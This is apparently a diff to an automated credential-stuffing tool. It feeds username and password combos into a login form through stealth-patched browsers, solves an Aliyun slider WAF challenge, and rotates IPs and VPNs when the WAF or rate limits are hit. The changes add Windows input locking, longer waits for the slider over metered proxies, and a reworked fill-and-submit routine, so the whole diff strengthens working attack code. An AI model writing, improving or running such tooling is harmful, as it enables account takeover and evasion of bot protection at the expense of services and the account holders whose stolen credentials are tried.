@@ -57,7 +57,17 @@ _lookup_exec = None
 _BG_TASKS: set[asyncio.Task] = set()
 _INIT_RESOLVER_HOSTS: set[str] = set()
 _BROWSER_MOUSE_LOCKS: "weakref.WeakKeyDictionary[object, asyncio.Lock]" = weakref.WeakKeyDictionary()
+_WINGUI_INPUT_LOCKS: "weakref.WeakKeyDictionary[object, asyncio.Lock]" = weakref.WeakKeyDictionary()
 _METERED_BOOT_SEMS: "weakref.WeakKeyDictionary[object, asyncio.Semaphore]" = weakref.WeakKeyDictionary()
+
+def _get_wingui_input_lock() -> asyncio.Lock:
+    """Serialize brief WinGUI focus/fill/drag bursts across Chrome windows to prevent OS focus stealing."""
+    loop = asyncio.get_running_loop()
+    lk = _WINGUI_INPUT_LOCKS.get(loop)
+    if lk is None:
+        lk = asyncio.Lock()
+        _WINGUI_INPUT_LOCKS[loop] = lk
+    return lk
 
 def _get_metered_boot_sem() -> asyncio.Semaphore:
     """Limit concurrent cold context boots on metered 10 Mbps pools to avoid bandwidth stampedes."""
@@ -87,6 +97,8 @@ _FAST_HUMAN_CONFIG = {
 }
 
 def _get_browser_mouse_lock(browser) -> asyncio.Lock:
+    if _PLAT.get('is_win') and _USING_PATCHRIGHT:
+        return _get_wingui_input_lock()
     if browser is None:
         return asyncio.Lock()
     lk = _BROWSER_MOUSE_LOCKS.get(browser)
@@ -2796,7 +2808,8 @@ async def _solve_waf_impl(page, ctx, drag_lock: asyncio.Lock | None = None, brin
 
     box = None
     _mount_waits = (0.05, 0.05, 0.07, 0.09, 0.12, 0.15)
-    for _mi in range(28):  # up to ~4.2s for cold Aliyun slider to mount (st0.vis already True)
+    _mount_cap = 40 if (_USING_PATCHRIGHT and _METER_PROXY is not None) else 28
+    for _mi in range(_mount_cap):  # wait for cold Aliyun slider to mount (extend over metered high-RTT proxies)
         try:
             box = await page.evaluate(_SLIDER_BOX_JS)
         except Exception:
@@ -5010,54 +5023,59 @@ async def do_login_via_browser(page, ctx, user: str, passw: str, wid: int = 0, w
                                 await page.wait_for_load_state('load', timeout=12000)
                             with contextlib.suppress(Exception):
                                 await page.wait_for_load_state('networkidle', timeout=5000)
-                        for _ftry in range(3):
-                            inputs_cur = await page.query_selector_all('input')
-                            if len(inputs_cur) >= 2:
-                                email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs_cur[0]
-                                pwd_input = await page.query_selector('input[type="password"]') or inputs_cur[1]
-                            await email_input.fill(user)
-                            await pwd_input.fill(passw)
-                            await asyncio.sleep(0.06 if _ftry == 0 else 0.12)
-                            try:
-                                if hasattr(email_input, 'input_value') and hasattr(pwd_input, 'input_value'):
-                                    if (await email_input.input_value()) == user and (await pwd_input.input_value()) == passw:
+                        _fill_lk = _get_wingui_input_lock() if _PLAT.get('is_win') else contextlib.nullcontext()
+                        async with _fill_lk:
+                            if hasattr(page, 'bring_to_front'):
+                                with contextlib.suppress(Exception):
+                                    await page.bring_to_front()
+                            for _ftry in range(3):
+                                inputs_cur = await page.query_selector_all('input')
+                                if len(inputs_cur) >= 2:
+                                    email_input = await page.query_selector('input[type="text"], input[type="email"]') or inputs_cur[0]
+                                    pwd_input = await page.query_selector('input[type="password"]') or inputs_cur[1]
+                                await email_input.fill(user)
+                                await pwd_input.fill(passw)
+                                await asyncio.sleep(0.06 if _ftry == 0 else 0.12)
+                                try:
+                                    if hasattr(email_input, 'input_value') and hasattr(pwd_input, 'input_value'):
+                                        if (await email_input.input_value()) == user and (await pwd_input.input_value()) == passw:
+                                            break
+                                    else:
                                         break
-                                else:
+                                except Exception:
                                     break
-                            except Exception:
-                                break
-                        btn = await page.query_selector('.content-but')
-                        if btn:
-                            _cls = (await btn.get_attribute('class')) or ''
-                            if 'content-but-no' in _cls:
-                                for _ in range(6):
-                                    try:
-                                        _e_ok = (not hasattr(email_input, 'input_value')) or (await email_input.input_value()) == user
-                                        _p_ok = (not hasattr(pwd_input, 'input_value')) or (await pwd_input.input_value()) == passw
-                                        if not (_e_ok and _p_ok):
-                                            await email_input.fill(user)
-                                            await pwd_input.fill(passw)
-                                        elif await page.evaluate(_client_err_js):
-                                            with contextlib.suppress(Exception):
-                                                page._obv_warmed = True
-                                            return 'CLIENT_INVALID_FMT'
-                                    except Exception:
-                                        break
-                                    await asyncio.sleep(0.08)
-                                    _cls = (await btn.get_attribute('class')) or ''
-                                    if 'content-but-no' not in _cls:
-                                        break
-                            try:
-                                await btn.click(timeout=3000)
-                            except Exception:
-                                _st_clk = await page.evaluate(_SLIDER_STATE_JS)
-                                if _st_clk and _st_clk.get('vis'):
-                                    api_result["had_waf"] = True
-                                    _skip_initial_submit = True
-                                else:
-                                    raise
-                        else:
-                            await page.keyboard.press('Enter')
+                            btn = await page.query_selector('.content-but')
+                            if btn:
+                                _cls = (await btn.get_attribute('class')) or ''
+                                if 'content-but-no' in _cls:
+                                    for _ in range(6):
+                                        try:
+                                            _e_ok = (not hasattr(email_input, 'input_value')) or (await email_input.input_value()) == user
+                                            _p_ok = (not hasattr(pwd_input, 'input_value')) or (await pwd_input.input_value()) == passw
+                                            if not (_e_ok and _p_ok):
+                                                await email_input.fill(user)
+                                                await pwd_input.fill(passw)
+                                            elif await page.evaluate(_client_err_js):
+                                                with contextlib.suppress(Exception):
+                                                    page._obv_warmed = True
+                                                return 'CLIENT_INVALID_FMT'
+                                        except Exception:
+                                            break
+                                        await asyncio.sleep(0.08)
+                                        _cls = (await btn.get_attribute('class')) or ''
+                                        if 'content-but-no' not in _cls:
+                                            break
+                                try:
+                                    await btn.click(timeout=3000)
+                                except Exception:
+                                    _st_clk = await page.evaluate(_SLIDER_STATE_JS)
+                                    if _st_clk and _st_clk.get('vis'):
+                                        api_result["had_waf"] = True
+                                        _skip_initial_submit = True
+                                    else:
+                                        raise
+                            else:
+                                await page.keyboard.press('Enter')
                         return 'SUBMITTED'
                     if await _pr_fill_and_submit() == 'CLIENT_INVALID_FMT':
                         return 'INVALID', {'message': 'Client_InvalidLengthOrFormat'}
@@ -6949,9 +6967,9 @@ def _needs_browser_drag_lock(shared_browser: bool, n_tabs: int) -> tuple[bool, b
     """Return (use_mouse_lock, bring_front): CDP touch & headless CloakBrowser isolate input per page."""
     if _PLAT.get('is_android') or _PLAT.get('is_termux_native'):
         return False, False
-    if HEADLESS and not _USING_STEALTH_PATCH:
+    if HEADLESS and not _USING_STEALTH_PATCH and not (_PLAT.get('is_win') and _USING_PATCHRIGHT):
         return False, False
-    return True, bool(shared_browser or n_tabs > 1)
+    return True, bool(shared_browser or n_tabs > 1 or (_PLAT.get('is_win') and _USING_PATCHRIGHT))
 
 
 # ── Worker Task Loop with Proxy & WAF Isolation ─────────────────────────────
@@ -7636,12 +7654,13 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
             try:
                 _boot_cm = _get_metered_boot_sem() if is_metered_slot else contextlib.nullcontext()
                 async with _boot_cm:
-                    if await open_context_and_page(rotate_ip=(rotate_ip or t > 0)):
-                        if await ensure_slider_cleared():
-                            return True
-                        if vpn_coord and t >= (tries - 1):
-                            stats['waf'] += 1
-                            await vpn_coord.on_waf_or_rate(seen_ep, 'init_slider', browser_state, stats)
+                    _opened_ctx = await open_context_and_page(rotate_ip=(rotate_ip or t > 0))
+                if _opened_ctx:
+                    if await ensure_slider_cleared():
+                        return True
+                    if vpn_coord and t >= (tries - 1):
+                        stats['waf'] += 1
+                        await vpn_coord.on_waf_or_rate(seen_ep, 'init_slider', browser_state, stats)
             except Exception as _re:
                 _last_ctx_err = _last_ctx_err or f"open:{type(_re).__name__}:{str(_re)[:24]}"
                 if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
